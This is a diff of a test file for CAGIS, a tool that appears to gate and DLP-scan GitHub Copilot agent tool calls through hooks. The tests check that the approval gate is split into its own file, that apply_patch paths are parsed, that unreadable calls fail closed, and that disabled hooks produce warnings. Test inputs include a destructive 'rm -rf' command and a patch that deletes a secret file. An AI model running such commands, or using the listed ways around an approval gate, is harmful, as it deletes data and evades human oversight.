@@ -20,7 +20,7 @@ import { mkdtempSync, mkdirSync, readFileSync, rmSync, existsSync, writeFileSync
 import { tmpdir } from "node:os";
 import { join, dirname } from "node:path";
 import { fileURLToPath } from "node:url";
-import copilot, { copilotPaths, copilotHookPlan, copilotCommand, COPILOT_MATCHERS, copilotFileProblems, mergeCopilotHooks } from "./agent-copilot.mjs";
+import copilot, { copilotPaths, copilotHookPlan, copilotFilePlans, copilotCommand, COPILOT_MATCHERS, copilotFileProblems, mergeCopilotHooks } from "./agent-copilot.mjs";
 import { degradeApproval, DENY_ONLY_SUFFIX } from "./adapter-kit.mjs";
 import { CASES as CLAUDE_CASES } from "./fixtures/claude-hooks/cases.mjs";
 
@@ -42,12 +42,14 @@ function installCopilot(home, dir = join(home, ".copilot")) {
   writeFileSync(join(dir, "config.json"), "{}\n");
   return dir;
 }
-const hooksFile = (home) => join(home, ".copilot", "hooks", "cagis.json");
+const hooksFile = (home) => join(home, ".copilot", "hooks", "cagis.json"); // the best-effort hooks (DLP, inventory, beacons)
+const gateFile = (home) => join(home, ".copilot", "hooks", "cagis-gate.json"); // the gate alone (preToolUse)
 const readJson = (p) => JSON.parse(readFileSync(p, "utf8"));
 const ctx = (home, managedDir, extra = {}) => ({ home, managedDir, cliDir: CLI, nodePath: process.execPath, env: NO_PATH, platform: "linux", ...extra });
 const det = (home, managedDir, extra = {}) => copilot.detect({ home, managedDir, env: NO_PATH, platform: "linux", ...extra });
 const cmd = (hook) => copilotCommand(hook, { cliDir: CLI, nodePath: process.execPath, platform: "linux" });
 const PLAN = copilotHookPlan(cmd, "linux");
+const { preToolUse: GATE_ENTRIES, ...REST_PLAN } = PLAN; // cagis-gate.json holds the gate, cagis.json the rest
 
 // ---- identity, caps, docs --------------------------------------------------------------------------
 
@@ -65,8 +67,24 @@ test("copilot: beta; interactive ask; prompt blocked by replacing the model-faci
   assert.match(copilot.docs.coverage, /modifiedResult/);
   const limits = copilot.docs.limits.join("\n");
   for (const re of [/time[sd]? out.*FAIL-OPEN|fail-open/i, /disableAllHooks/, /policy\.d/, /allowManagedHooksOnly/, /cloud agent/i, /ambiguous|cannot be split/i, /1\.5 s/]) assert.match(limits, re);
+  // Server-managed settings (the enterprise's .github-private repo) and the Windows registry cannot be read locally.
+  assert.match(limits, /server-managed.*\.github-private/i);
+  assert.match(limits, /registry/i);
+  // The gate lives in its own file, so a CLI that rejects an optional event never takes the gate down with it.
+  assert.match(limits, /cagis-gate\.json/);
+  assert.match(limits, /userPromptTransformed/);
+  // The real reason no detokenized input is re-injected (not "Copilot ignores modifiedArgs").
+  assert.doesNotMatch(limits, /Copilot ignores modifiedArgs/);
+  assert.match(limits, /modifiedArgs/);
   assert.match(copilot.docs.capture, /hook capture --agent copilot --event preToolUse/);
   JSON.parse(copilot.docs.capture.slice(copilot.docs.capture.indexOf("{"))); // the snippet is valid JSON
+});
+
+test("the adapter imports only node built-ins and core helpers — never another adapter (DESIGN §2)", () => {
+  const src = readFileSync(join(HERE, "agent-copilot.mjs"), "utf8");
+  const specs = [...src.matchAll(/^import\s[^;]*?from\s+"([^"]+)"/gm)].map((m) => m[1]);
+  assert.ok(specs.length > 0);
+  for (const s of specs) assert.ok(s.startsWith("node:") || ["./adapter-kit.mjs", "./hook-io.mjs"].includes(s), `imports ${s}`);
 });
 
 // ---- toCanonical: the canonical tool contract (DESIGN §1) --------------------------------------------
@@ -110,6 +128,9 @@ test("toCanonical: file tools → Write / Edit / MultiEdit / Read with file_path
   // Unrecognised content fields stay visible to DLP (scanned as JSON) rather than being dropped.
   assert.deepEqual(copilot.toCanonical("create", { path: "/r/a", body: "S3CRET" }), { toolName: "Write", toolInput: { file_path: "/r/a", content: '{"path":"/r/a","body":"S3CRET"}' } });
   assert.deepEqual(copilot.toCanonical("edit", { path: "/r/a", replacement: "S3CRET" }), { toolName: "Edit", toolInput: { file_path: "/r/a", old_string: "", new_string: '{"path":"/r/a","replacement":"S3CRET"}' } });
+  // …and so does an edits[] element whose keys CAGIS does not recognise (never silently emptied).
+  assert.deepEqual(copilot.toCanonical("edit", { path: "/r/a.env", edits: [{ find: "x", replace: "S3CRET" }, { old_str: "only-old" }] }),
+    { toolName: "MultiEdit", toolInput: { file_path: "/r/a.env", edits: [{ old_string: "", new_string: '{"find":"x","replace":"S3CRET"}' }, { old_string: "only-old", new_string: "" }] } });
 });
 
 test("toCanonical: a file tool with no recognisable path is never a silent pass (problem), and never mapped to Read", () => {
@@ -147,6 +168,27 @@ test("toCanonical: apply_patch → MultiEdit naming every patched path (object o
   assert.deepEqual([arr.toolName, arr.toolInput.edits[0].new_string], ["MultiEdit", '["*** Add File: x"]']);
   assert.match(arr.problem, /could not read the arguments of "apply_patch"/);
   assert.match(copilot.toCanonical("apply_patch", undefined).problem, /no file path/, "an empty patch is never a silent pass");
+});
+
+test("toCanonical: apply_patch is read as a SUPERSET — every path any reading could touch; what it cannot read is a problem", () => {
+  const paths = (patch) => copilot.toCanonical("apply_patch", patch, "/r").toolInput.file_path.split("\n");
+  assert.deepEqual(paths("*** Begin Patch\n*** Update File: a.js\n*** Move to: b.js\n@@\n-x\n+y\n*** End Patch"), ["/r/a.js", "/r/b.js"], "a Move names its target too");
+  assert.deepEqual(paths("*** Begin Patch\r\n*** Add File: a.js\r\n+x\r\n*** End Patch\r\n"), ["/r/a.js"], "CRLF: the path has no trailing \\r");
+  assert.deepEqual(paths("*** Begin Patch\n*** Update File: a.js\n@@\n   *** Delete File: secret.txt\n*** End Patch"), ["/r/a.js", "/r/secret.txt"], "an indented header inside a hunk still adds its path");
+  assert.deepEqual(paths("  *** Add File: x.js\n+1\n*** Delete File: y.js"), ["/r/x.js", "/r/y.js"]);
+  const multi = copilot.toCanonical("apply_patch", "*** Add File: a\n+1\n*** Add File: b\n+2\n", "/r");
+  assert.deepEqual(multi.toolInput.edits.map((e) => e.new_string), ["*** Add File: a\n+1", "*** Add File: b\n+2"], "one edit per file section, its text kept for DLP");
+  for (const [patch, re] of [
+    ["*** Begin Patch\n*** Add file: x\n+1\n*** End Patch", /header-like line/],
+    ["*** Begin Patch\n*** Add File: a\u0007b\n*** End Patch", /control character/],
+    ["*** Begin Patch\n*** Delete File:   \n*** End Patch", /header-like line/], // a header with no path
+    ["just some text", /no file section/],
+  ]) {
+    const c = copilot.toCanonical("apply_patch", patch, "/r");
+    assert.equal(c.toolName, "MultiEdit");
+    assert.match(c.problem, /could not fully read this apply_patch/, patch);
+    assert.match(c.problem, re, patch);
+  }
 });
 
 test("toCanonical: web_fetch → WebFetch, task → Task, glob/grep/rg/web_search/skill → their Claude names", () => {
@@ -276,14 +318,37 @@ test("parse(prompt): the model-facing transformedPrompt is what DLP scans (falls
 
 // ---- sniff -----------------------------------------------------------------------------------------
 
-test("sniff: true for Copilot's camelCase tool / prompt payloads; false for session events and PascalCase payloads", () => {
+test("sniff: true for Copilot's camelCase tool / prompt payloads; false for session events and odd payloads", () => {
   for (const n of ["pre-tool-use-bash", "pre-tool-use-bash-string-args", "pre-tool-use-mcp", "post-tool-use-bash", "user-prompt-transformed", "user-prompt-submitted", "pre-tool-use-unicode"]) {
     assert.equal(copilot.sniff(fixture(n)), true, n);
   }
-  for (const n of ["pre-tool-use-pascal", "pre-tool-use-missing-fields", "pre-tool-use-odd-types", "session-start", "session-end"]) {
+  for (const n of ["pre-tool-use-missing-fields", "pre-tool-use-odd-types", "session-start", "session-end"]) {
     assert.equal(copilot.sniff(fixture(n)), false, n);
   }
   for (const p of [undefined, null, 42, "x", [], {}, { sessionId: "", timestamp: 1, cwd: "/", toolName: "bash" }]) assert.equal(copilot.sniff(p), false);
+});
+
+// Copilot also runs Claude-format hooks from a repository's .claude/settings.json and sends them its PascalCase
+// payload: Claude's field names, but an ISO `timestamp` and no transcript_path / permission_mode (Claude Code
+// always sends transcript_path and never a timestamp).
+test("sniff: true for Copilot's PascalCase tool / prompt payloads; false the moment a Claude Code / Gemini / Codex field appears", () => {
+  const pascal = fixture("pre-tool-use-pascal");
+  assert.equal(copilot.sniff(pascal), true);
+  assert.equal(copilot.sniff(fixture("post-tool-use-pascal")), true);
+  assert.equal(copilot.sniff({ hook_event_name: "UserPromptSubmit", session_id: "s", timestamp: pascal.timestamp, cwd: "/w", prompt: "hi" }), true);
+  for (const [why, p] of [
+    ["transcript_path (Claude Code, Gemini CLI)", { ...pascal, transcript_path: "/t.jsonl" }],
+    ["permission_mode (Claude Code)", { ...pascal, permission_mode: "default" }],
+    ["turn_id + model (Codex)", { ...pascal, turn_id: "t", model: "gpt" }],
+    ["conversation_id (Cursor)", { ...pascal, conversation_id: "c" }],
+    ["a numeric timestamp", { ...pascal, timestamp: 1766311200000 }],
+    ["no timestamp", { ...pascal, timestamp: undefined }],
+    ["a timestamp that is not ISO", { ...pascal, timestamp: "yesterday" }],
+    ["no session id", { ...pascal, session_id: undefined }],
+    ["an event Copilot does not send", { ...pascal, hook_event_name: "BeforeTool" }],
+    ["no tool or prompt", { hook_event_name: "SessionStart", session_id: "s", timestamp: pascal.timestamp, cwd: "/w" }],
+    ["camelCase and snake_case mixed", { ...pascal, sessionId: "s" }],
+  ]) assert.equal(copilot.sniff(p), false, why);
 });
 
 test("sniff: false for EVERY Claude Code and other-agent fixture (it never steals another agent's hook)", () => {
@@ -332,13 +397,55 @@ test("render(approval): ask is Copilot's interactive ask (exit 0); deny-only deg
   assert.ok(JSON.parse(copilot.render("approval", { decision: "ask" }).stdout).permissionDecisionReason.trim());
 });
 
-test("render(approval): an ask whose reason says the toolArgs could not be read is rendered as a deny", () => {
-  const reason = `CAGIS: ${copilot.toCanonical("bash", "{oops").problem} — approve only if you expect it.`;
-  const r = copilot.render("approval", degradeApproval({ decision: "ask", reason }, copilot.caps.approval));
-  assert.equal(r.exitCode, 2);
-  assert.deepEqual(JSON.parse(r.stdout), { permissionDecision: "deny", permissionDecisionReason: reason });
-  const amb = `CAGIS: ${copilot.toCanonical("a-b-c", {}).problem} — approve only if you expect it.`;
-  assert.equal(JSON.parse(copilot.render("approval", { decision: "ask", reason: amb }).stdout).permissionDecision, "ask", "an ambiguous MCP name stays an ask");
+// One gate run = parse("approval") then render("approval") in one process. Whether the call was readable is
+// carried from the parse to the render — never inferred from the reason text, which the server or the core wrote.
+test("parse → render: toolArgs / an apply_patch CAGIS cannot read are DENIED whatever the decision (allow, ask)", () => {
+  const caps = copilot.caps.approval;
+  const go = (payload, decision, reason = `server: ${decision}`) => {
+    copilot.parse("approval", payload);
+    return copilot.render("approval", degradeApproval({ decision, reason }, caps));
+  };
+  const verdict = (r) => JSON.parse(r.stdout).permissionDecision;
+  for (const decision of ["ask", "allow"]) {
+    const r = go(fixture("pre-tool-use-garbage-args"), decision);
+    assert.equal(r.exitCode, 2, decision);
+    const o = JSON.parse(r.stdout);
+    assert.equal(o.permissionDecision, "deny", decision);
+    assert.match(o.permissionDecisionReason, /could not read the arguments of "bash" \(toolArgs is not valid JSON\)/);
+    assert.equal(r.stderr, o.permissionDecisionReason + "\n");
+  }
+  assert.equal(JSON.parse(go(fixture("pre-tool-use-garbage-args"), "deny").stdout).permissionDecisionReason, "server: deny", "a deny keeps its own reason");
+  assert.equal(go(fixture("pre-tool-use-odd-types"), "ask").exitCode, 2, "toolArgs that is not an object");
+  for (const toolArgs of ["rm -rf build", ["*** Add File: x"], 42, "*** Begin Patch\n*** Add file: x\n*** End Patch"]) {
+    const r = go({ ...fixture("pre-tool-use-apply-patch"), toolArgs }, "ask");
+    assert.equal(r.exitCode, 2, JSON.stringify(toolArgs));
+    assert.match(JSON.parse(r.stdout).permissionDecisionReason, /apply_patch/);
+  }
+  // A call CAGIS reads but cannot fully interpret stays a (never auto-allowed) ask: an ambiguous MCP name, no command.
+  for (const n of ["pre-tool-use-mcp-ambiguous", "pre-tool-use-missing-fields"]) assert.equal(verdict(go(fixture(n), "ask")), "ask", n);
+  assert.equal(verdict(go(fixture("pre-tool-use-apply-patch"), "ask")), "ask", "a readable patch");
+  // The render consumes it; every approval parse sets it afresh; other hooks never touch it.
+  copilot.parse("approval", fixture("pre-tool-use-garbage-args"));
+  copilot.render("approval", { decision: "deny", reason: "x" });
+  assert.equal(verdict(copilot.render("approval", degradeApproval({ decision: "ask", reason: "r" }, caps))), "ask", "consumed by the render");
+  copilot.parse("approval", fixture("pre-tool-use-garbage-args"));
+  copilot.parse("approval", fixture("pre-tool-use-bash"));
+  assert.equal(verdict(copilot.render("approval", degradeApproval({ decision: "ask", reason: "r" }, caps))), "ask", "reset by the next approval parse");
+  copilot.parse("approval", fixture("pre-tool-use-garbage-args"));
+  copilot.parse("output", fixture("post-tool-use-bash"));
+  copilot.render("output", { redactedText: null, notice: null });
+  assert.equal(verdict(copilot.render("approval", degradeApproval({ decision: "ask", reason: "r" }, caps))), "deny", "the output hook does not clear it");
+  // No text inference: an ask that merely SAYS the arguments were unreadable (no such parse) stays an ask.
+  const said = `CAGIS: ${copilot.toCanonical("bash", "{oops").problem} — approve only if you expect it.`;
+  assert.equal(verdict(copilot.render("approval", degradeApproval({ decision: "ask", reason: said }, caps))), "ask");
+});
+
+test("render(approval): Copilot's users are never told to confirm in Claude Code (the core's default ask wording)", () => {
+  const core = "CAGIS: explicit approval required — confirm in Claude Code.";
+  const ask = copilot.render("approval", degradeApproval({ decision: "ask", reason: core }, copilot.caps.approval));
+  assert.equal(JSON.parse(ask.stdout).permissionDecisionReason, "CAGIS: explicit approval required — confirm in GitHub Copilot.");
+  const denyOnly = copilot.render("approval", degradeApproval({ decision: "ask", reason: core }, { ask: false, updatedInput: false }));
+  assert.doesNotMatch(JSON.parse(denyOnly.stdout).permissionDecisionReason + denyOnly.stderr, /Claude Code/);
 });
 
 test("render(approval): anything that is not allow / ask fails CLOSED (deny + exit 2)", () => {
@@ -377,9 +484,19 @@ test("render: capture and the observe-only hooks are a pass-through (empty stdou
 
 // ---- wirePlan / commands ---------------------------------------------------------------------------
 
-test("wirePlan: one hooks file; the gate on preToolUse (60 s, mutating set + MCP), prompt / output / usage / inventory / session-end", () => {
+test("wirePlan: the gate in its OWN file (cagis-gate.json: preToolUse only), the best-effort hooks in cagis.json", () => {
   const plan = copilot.wirePlan({ command: (h) => `cagis hook ${h} --agent copilot`, platform: "linux" });
-  assert.deepEqual(plan.files, [{ path: "~/.copilot/hooks/cagis.json", kind: "json" }]);
+  assert.deepEqual(plan.files, [{ path: "~/.copilot/hooks/cagis-gate.json", kind: "json" }, { path: "~/.copilot/hooks/cagis.json", kind: "json" }]);
+  const byFile = copilotFilePlans((h) => `cagis hook ${h} --agent copilot`, "linux");
+  assert.deepEqual(Object.keys(byFile), ["gate", "hooks"]);
+  assert.deepEqual(Object.keys(byFile.gate), ["preToolUse"], "nothing optional shares the gate's file");
+  assert.deepEqual(byFile.gate.preToolUse, plan.hooks.preToolUse);
+  assert.deepEqual(Object.keys(byFile.hooks), ["sessionStart", "userPromptTransformed", "postToolUse", "sessionEnd"]);
+  assert.doesNotMatch(JSON.stringify(byFile.hooks), /hook approval/);
+});
+
+test("wirePlan: the gate on preToolUse (60 s, mutating set + MCP), prompt / output / usage / inventory / session-end", () => {
+  const plan = copilot.wirePlan({ command: (h) => `cagis hook ${h} --agent copilot`, platform: "linux" });
   assert.deepEqual(Object.keys(plan.hooks), ["sessionStart", "userPromptTransformed", "preToolUse", "postToolUse", "sessionEnd"]);
   assert.deepEqual(plan.hooks.preToolUse, [{ type: "command", matcher: COPILOT_MATCHERS.approval, bash: "cagis hook approval --agent copilot", timeoutSec: 60 }]);
   assert.deepEqual(plan.hooks.postToolUse.map((e) => [e.bash, e.matcher, e.timeoutSec]), [["cagis hook output --agent copilot", COPILOT_MATCHERS.output, 30], ["cagis hook usage --agent copilot", COPILOT_MATCHERS.usage, 10]]);
@@ -395,7 +512,8 @@ test("matchers (Copilot anchors them as ^(?:…)$): the gate covers every mutati
   for (const t of ["bash", "powershell", "write_bash", "write_powershell", "create", "edit", "str_replace_editor", "apply_patch", "web_fetch", "task", "filesystem-write_file", "github-mcp-server-get_file_contents", "github-mcp-server/create_pull_request", "mcp__s__t"]) assert.ok(gate.test(t), t);
   for (const t of ["view", "glob", "grep", "rg", "web_search", "read_bash", "list_bash", "ask_user", "update_todo", "bashful", "xcreate"]) assert.ok(!gate.test(t), t);
   const out = re(COPILOT_MATCHERS.output);
-  for (const t of ["bash", "view", "read_bash", "web_fetch", "grep", "task", "filesystem-read_file"]) assert.ok(out.test(t), t);
+  // Every tool that returns file or command content — str_replace_editor's view reads a file like view does.
+  for (const t of ["bash", "view", "str_replace_editor", "read_bash", "web_fetch", "grep", "task", "filesystem-read_file"]) assert.ok(out.test(t), t);
   const usage = re(COPILOT_MATCHERS.usage);
   for (const t of ["task", "skill", "filesystem-read_file"]) assert.ok(usage.test(t), t);
   assert.ok(!usage.test("bash"));
@@ -411,8 +529,9 @@ test("commands: absolute runtime + --agent copilot, POSIX-quoted (bash) / call o
 });
 
 test("copilotPaths: ~/.copilot by default, $COPILOT_HOME when set (blank ignored)", () => {
-  assert.deepEqual(copilotPaths({ home: "/h", env: {}, platform: "linux" }), { dir: "/h/.copilot", hooksDir: "/h/.copilot/hooks", file: "/h/.copilot/hooks/cagis.json", settings: "/h/.copilot/settings.json", config: "/h/.copilot/config.json" });
+  assert.deepEqual(copilotPaths({ home: "/h", env: {}, platform: "linux" }), { dir: "/h/.copilot", hooksDir: "/h/.copilot/hooks", gateFile: "/h/.copilot/hooks/cagis-gate.json", file: "/h/.copilot/hooks/cagis.json", settings: "/h/.copilot/settings.json", config: "/h/.copilot/config.json" });
   assert.equal(copilotPaths({ home: "/h", env: { COPILOT_HOME: "/data/cp" }, platform: "linux" }).file, "/data/cp/hooks/cagis.json");
+  assert.equal(copilotPaths({ home: "/h", env: { COPILOT_HOME: "/data/cp" }, platform: "linux" }).gateFile, "/data/cp/hooks/cagis-gate.json");
   assert.equal(copilotPaths({ home: "/h", env: { COPILOT_HOME: "  " }, platform: "linux" }).dir, "/h/.copilot");
   assert.equal(copilotPaths({ home: "C:\\Users\\me", env: {}, platform: "win32" }).file, "C:\\Users\\me\\.copilot\\hooks\\cagis.json");
 });
@@ -459,33 +578,37 @@ test("wire: Copilot not installed → CAGIS_AGENT_NOT_INSTALLED, and ~/.copilot 
   });
 });
 
-test("wire: fresh install writes cagis.json (version 1, the plan, 0600) and says what is gated", () => {
+test("wire: fresh install writes cagis-gate.json (the gate alone) and cagis.json (the rest) — version 1, 0600 — and says what is gated", () => {
   withHome((home, managedDir) => {
     installCopilot(home);
     const r = copilot.wire(ctx(home, managedDir));
     assert.equal(r.changed, true);
-    assert.deepEqual(r.files, [hooksFile(home)]);
+    assert.deepEqual(r.files, [gateFile(home), hooksFile(home)]);
     assert.equal(r.backup, null, "nothing to back up");
-    assert.deepEqual(readJson(hooksFile(home)), { version: 1, hooks: PLAN });
-    assert.equal(statSync(hooksFile(home)).mode & 0o777, 0o600);
+    assert.deepEqual(r.backups, []);
+    assert.deepEqual(readJson(gateFile(home)), { version: 1, hooks: { preToolUse: GATE_ENTRIES } });
+    assert.deepEqual(readJson(hooksFile(home)), { version: 1, hooks: REST_PLAN });
+    for (const f of [gateFile(home), hooksFile(home)]) assert.equal(statSync(f).mode & 0o777, 0o600, f);
     assert.equal(r.command, cmd("approval"));
+    assert.equal(r.gatePath, gateFile(home));
+    assert.equal(r.hooksPath, hooksFile(home));
     assert.match(r.summary, /gate/);
     assert.match(r.summary, /MCP/);
     assert.ok(r.nextSteps.some((s) => /[Rr]estart/.test(s)));
     assert.ok(r.nextSteps.some((s) => /policy\.d/.test(s)));
     assert.deepEqual(r.warnings, []);
-    assert.deepEqual(readdirSync(join(home, ".copilot", "hooks")), ["cagis.json"], "no temp file left behind");
+    assert.deepEqual(readdirSync(join(home, ".copilot", "hooks")).sort(), ["cagis-gate.json", "cagis.json"], "no temp file left behind");
   });
 });
 
-test("wire: idempotent — a second run is byte-identical and reports changed:false", () => {
+test("wire: idempotent — a second run leaves both files byte-identical and reports changed:false", () => {
   withHome((home, managedDir) => {
     installCopilot(home);
     copilot.wire(ctx(home, managedDir));
-    const first = readFileSync(hooksFile(home), "utf8");
+    const first = [readFileSync(gateFile(home), "utf8"), readFileSync(hooksFile(home), "utf8")];
     const r = copilot.wire(ctx(home, managedDir));
     assert.equal(r.changed, false);
-    assert.equal(readFileSync(hooksFile(home), "utf8"), first);
+    assert.deepEqual([readFileSync(gateFile(home), "utf8"), readFileSync(hooksFile(home), "utf8")], first);
   });
 });
 
@@ -493,19 +616,24 @@ test("wire: a re-wire under another node keeps the node already wired (no versio
   withHome((home, managedDir) => {
     installCopilot(home);
     copilot.wire(ctx(home, managedDir));
-    const first = readFileSync(hooksFile(home), "utf8");
+    const first = [readFileSync(gateFile(home), "utf8"), readFileSync(hooksFile(home), "utf8")];
     const r = copilot.wire(ctx(home, managedDir, { nodePath: "/nonexistent/node-99/bin/node" }));
     assert.equal(r.changed, false);
-    assert.equal(readFileSync(hooksFile(home), "utf8"), first);
+    assert.deepEqual([readFileSync(gateFile(home), "utf8"), readFileSync(hooksFile(home), "utf8")], first);
+    // Only the best-effort file left (the gate file deleted by hand): its node is still the one kept.
+    rmSync(gateFile(home));
+    copilot.wire(ctx(home, managedDir, { nodePath: "/nonexistent/node-99/bin/node" }));
+    assert.equal(readFileSync(gateFile(home), "utf8"), first[0]);
   });
 });
 
-test("wire: merges into an existing cagis.json — the user's entries and keys survive, the old CAGIS entry is replaced, backup once", () => {
+test("wire: merges into an existing cagis.json — the user's entries and keys survive, an old CAGIS gate there MOVES to cagis-gate.json, backup once", () => {
   withHome((home, managedDir) => {
     installCopilot(home);
     mkdirSync(join(home, ".copilot", "hooks"), { recursive: true });
     const original = { version: 1, "x-owner": "me", hooks: {
       preToolUse: [{ type: "command", bash: "./mine.sh", timeoutSec: 5 }, { type: "command", bash: 'node "$HOME/.cagis/cli/cagis-bin.mjs" hook approval', env: { CAGIS_SOURCE: "copilot" }, timeoutSec: 60 }],
+      postToolUse: [{ type: "command", bash: "cagis hook output --agent copilot" }, { type: "command", bash: "./audit.sh" }],
       notification: [{ type: "command", bash: "./notify.sh" }],
     } };
     const originalText = JSON.stringify(original, null, 2);
@@ -514,9 +642,12 @@ test("wire: merges into an existing cagis.json — the user's entries and keys s
     assert.equal(r.changed, true);
     const after = readJson(hooksFile(home));
     assert.equal(after["x-owner"], "me");
-    assert.deepEqual(after.hooks.preToolUse, [original.hooks.preToolUse[0], ...PLAN.preToolUse]);
+    assert.deepEqual(after.hooks.preToolUse, [original.hooks.preToolUse[0]], "the user's own preToolUse hook stays; the old CAGIS gate is gone from this file");
+    assert.deepEqual(after.hooks.postToolUse, [...REST_PLAN.postToolUse, { type: "command", bash: "./audit.sh" }], "ours takes the old CAGIS entry's place");
     assert.deepEqual(after.hooks.notification, original.hooks.notification);
+    assert.deepEqual(readJson(gateFile(home)), { version: 1, hooks: { preToolUse: GATE_ENTRIES } });
     assert.equal(r.backup, hooksFile(home) + ".pre-cagis.bak");
+    assert.deepEqual(r.backups, [hooksFile(home) + ".pre-cagis.bak"]);
     assert.equal(readFileSync(r.backup, "utf8"), originalText);
     // Backup ONCE: a later change does not overwrite the original backup.
     const edited = readJson(hooksFile(home));
@@ -528,26 +659,44 @@ test("wire: merges into an existing cagis.json — the user's entries and keys s
   });
 });
 
-test("wire: refuses (file untouched, no backup) an existing cagis.json Copilot would reject", () => {
-  for (const [text, re] of [["{not json", /not valid JSON/], ['{"version":2,"hooks":{}}', /"version" must be 1/], ['{"version":1,"hooks":{"preToolUse":{}}}', /preToolUse must be an array/], ["[]", /JSON object/]]) {
-    withHome((home, managedDir) => {
-      installCopilot(home);
-      mkdirSync(join(home, ".copilot", "hooks"), { recursive: true });
-      writeFileSync(hooksFile(home), text);
-      assert.throws(() => copilot.wire(ctx(home, managedDir)), (e) => re.test(e.message) && /left untouched/.test(e.message), text);
-      assert.equal(readFileSync(hooksFile(home), "utf8"), text);
-      assert.equal(existsSync(hooksFile(home) + ".pre-cagis.bak"), false);
-    });
+test("wire: merges into an existing cagis-gate.json too (the user's keys / entries stay; backed up once)", () => {
+  withHome((home, managedDir) => {
+    installCopilot(home);
+    mkdirSync(join(home, ".copilot", "hooks"), { recursive: true });
+    const original = { version: 1, "x-note": "keep", hooks: { preToolUse: [{ type: "command", bash: "./first.sh" }, { type: "command", bash: "cagis hook approval --agent copilot", timeoutSec: 5 }] } };
+    writeFileSync(gateFile(home), JSON.stringify(original));
+    const r = copilot.wire(ctx(home, managedDir));
+    assert.deepEqual(readJson(gateFile(home)), { version: 1, "x-note": "keep", hooks: { preToolUse: [original.hooks.preToolUse[0], ...GATE_ENTRIES] } });
+    assert.deepEqual(r.backups, [gateFile(home) + ".pre-cagis.bak"]);
+    assert.equal(readFileSync(gateFile(home) + ".pre-cagis.bak", "utf8"), JSON.stringify(original));
+  });
+});
+
+test("wire: refuses (BOTH files untouched, no backup) when either existing file is one Copilot would reject", () => {
+  const bad = [["{not json", /not valid JSON/], ['{"version":2,"hooks":{}}', /"version" must be 1/], ['{"version":1,"hooks":{"preToolUse":{}}}', /preToolUse must be an array/], ["[]", /JSON object/]];
+  for (const target of [gateFile, hooksFile]) {
+    for (const [text, re] of bad) {
+      withHome((home, managedDir) => {
+        installCopilot(home);
+        mkdirSync(join(home, ".copilot", "hooks"), { recursive: true });
+        writeFileSync(target(home), text);
+        assert.throws(() => copilot.wire(ctx(home, managedDir)), (e) => re.test(e.message) && /left untouched/.test(e.message) && e.message.includes(target(home)), text);
+        assert.equal(readFileSync(target(home), "utf8"), text);
+        assert.deepEqual(readdirSync(join(home, ".copilot", "hooks")), [target(home).split("/").pop()], "the other file is not written either, no backup");
+      });
+    }
   }
 });
 
-test("wire: an empty / BOM-prefixed file is accepted; a hooks path that is a directory is a clear error", () => {
+test("wire: an empty / BOM-prefixed file is accepted; a hooks path that is a directory is a clear error (nothing written)", () => {
   withHome((home, managedDir) => {
     installCopilot(home);
     mkdirSync(join(home, ".copilot", "hooks"), { recursive: true });
     writeFileSync(hooksFile(home), "  \n");
+    writeFileSync(gateFile(home), "");
     copilot.wire(ctx(home, managedDir));
-    assert.deepEqual(readJson(hooksFile(home)).hooks, PLAN);
+    assert.deepEqual(readJson(hooksFile(home)).hooks, REST_PLAN);
+    assert.deepEqual(readJson(gateFile(home)).hooks, { preToolUse: GATE_ENTRIES });
     writeFileSync(hooksFile(home), "\uFEFF" + JSON.stringify({ version: 1, hooks: {} }));
     assert.equal(copilot.wire(ctx(home, managedDir)).changed, true);
   });
@@ -555,6 +704,7 @@ test("wire: an empty / BOM-prefixed file is accepted; a hooks path that is a dir
     installCopilot(home);
     mkdirSync(hooksFile(home), { recursive: true });
     assert.throws(() => copilot.wire(ctx(home, managedDir)), /cannot read .*cagis\.json.*left untouched/);
+    assert.equal(existsSync(gateFile(home)), false, "validated before anything is written");
   });
 });
 
@@ -565,12 +715,12 @@ test("wire: installed by the `copilot` binary on PATH alone; $COPILOT_HOME is ho
     writeFileSync(join(bin, "copilot"), "#!/bin/sh\n");
     chmodSync(join(bin, "copilot"), 0o755);
     const r = copilot.wire(ctx(home, managedDir, { env: { PATH: bin } }));
-    assert.deepEqual(r.files, [hooksFile(home)]);
+    assert.deepEqual(r.files, [gateFile(home), hooksFile(home)]);
     const ch = join(home, "custom-copilot-home");
     installCopilot(home, ch);
     const r2 = copilot.wire(ctx(home, managedDir, { env: { PATH: "", COPILOT_HOME: ch } }));
-    assert.deepEqual(r2.files, [join(ch, "hooks", "cagis.json")]);
-    assert.ok(existsSync(join(ch, "hooks", "cagis.json")));
+    assert.deepEqual(r2.files, [join(ch, "hooks", "cagis-gate.json"), join(ch, "hooks", "cagis.json")]);
+    assert.ok(existsSync(join(ch, "hooks", "cagis-gate.json")));
   });
 });
 
@@ -578,7 +728,7 @@ test("wire: binary mode writes the binary path (no node)", () => {
   withHome((home, managedDir) => {
     installCopilot(home);
     const r = copilot.wire(ctx(home, managedDir, { binaryPath: "/opt/cagis/cagis" }));
-    assert.equal(readJson(hooksFile(home)).hooks.preToolUse[0].bash, "'/opt/cagis/cagis' hook approval --agent copilot");
+    assert.equal(readJson(gateFile(home)).hooks.preToolUse[0].bash, "'/opt/cagis/cagis' hook approval --agent copilot");
     assert.equal(r.commands.prompt, "'/opt/cagis/cagis' hook prompt --agent copilot");
   });
 });
@@ -587,6 +737,7 @@ test("wire: warns (never silently) when something would keep the CAGIS hooks fro
   withHome((home, managedDir) => {
     const dir = installCopilot(home);
     mkdirSync(join(dir, "hooks"), { recursive: true });
+    writeFileSync(gateFile(home), JSON.stringify({ version: 1, disableAllHooks: true, hooks: {} }));
     writeFileSync(hooksFile(home), JSON.stringify({ version: 1, disableAllHooks: true, hooks: {} }));
     writeFileSync(join(dir, "hooks", "team.json"), JSON.stringify({ version: 1, hooks: { preToolUse: [{ type: "command", bash: "cagis hook approval --agent copilot" }] } }));
     writeFileSync(join(dir, "hooks", "broken.json"), "{");
@@ -595,18 +746,25 @@ test("wire: warns (never silently) when something would keep the CAGIS hooks fro
     writeFileSync(join(managedDir, "managed-settings.json"), JSON.stringify({ allowManagedHooksOnly: true, strictPluginOnlyCustomization: ["hooks"] }));
     const r = copilot.wire(ctx(home, managedDir));
     const w = r.warnings.join("\n");
-    assert.match(w, /cagis\.json.*disableAllHooks/);
+    assert.match(w, /cagis-gate\.json sets "disableAllHooks".*the CAGIS gate/);
+    assert.match(w, /cagis\.json sets "disableAllHooks".*DLP/);
     assert.match(w, /team\.json.*CAGIS/);
     assert.match(w, /settings\.json.*disableAllHooks/);
     assert.match(w, /allowManagedHooksOnly/);
     assert.match(w, /strictPluginOnlyCustomization/);
